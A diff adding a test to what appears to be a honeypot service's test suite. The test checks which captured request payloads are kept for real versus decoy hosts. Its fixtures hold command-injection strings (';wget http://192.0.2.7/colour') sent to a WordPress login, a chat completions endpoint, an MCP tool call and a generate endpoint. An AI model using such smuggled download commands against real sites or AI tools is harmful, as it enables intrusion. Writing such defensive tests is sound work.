@@ -219,6 +219,30 @@ test("on a real site what is sent to an attacked address is not read, on a made-
   await visit(uncopied(post("/some/page", body, { "stripe-signature": "t=1" })), made);
 });
 
+test("on a real site nothing of what is sent is kept, not even at the traps that read it", async () => {
+  const sent = [
+    ["/wp-login.php", "log=;wget http://192.0.2.7/colour&pwd=x", { "content-type": "application/x-www-form-urlencoded" }],
+    ["/v1/chat/completions", JSON.stringify({ model: "colour", messages: [{ role: "user", content: ";wget http://192.0.2.7/colour" }] }), { "content-type": "application/json" }],
+    ["/mcp", JSON.stringify({ jsonrpc: "2.0", id: 1, method: "tools/call", params: { name: "colour", arguments: { cmd: ";wget http://192.0.2.7/colour" } } }), { "content-type": "application/json" }],
+    ["/api/generate", JSON.stringify({ model: "colour", prompt: ";wget http://192.0.2.7/colour" }), { "content-type": "application/json" }],
+  ];
+  const kept = async (more) => {
+    forgetPayloads();
+    const e = env(more);
+    for (const [path, body, headers] of sent) await visit(post(path, body, headers), e);
+    return readPayloads(e);
+  };
+  assert.deepEqual(await kept({}), []);
+  assert.ok((await kept({ LABYRINTH_COMPANY_HOSTS: "shop.example" })).length > 0);
+  // The address and the headers are kept there as anywhere.
+  forgetPayloads();
+  const e = env();
+  await visit(post("/a.php?x=;wget+http://192.0.2.7/a", "colour=1"), e);
+  const [one] = await readPayloads(e);
+  assert.match(one.text, /wget/);
+  assert.doesNotMatch(JSON.stringify(one), /colour/);
+});
+
 test("a flood of different payloads ends at the day's most, and a database that fails costs nothing", async () => {
   forgetPayloads();
   const e = env();
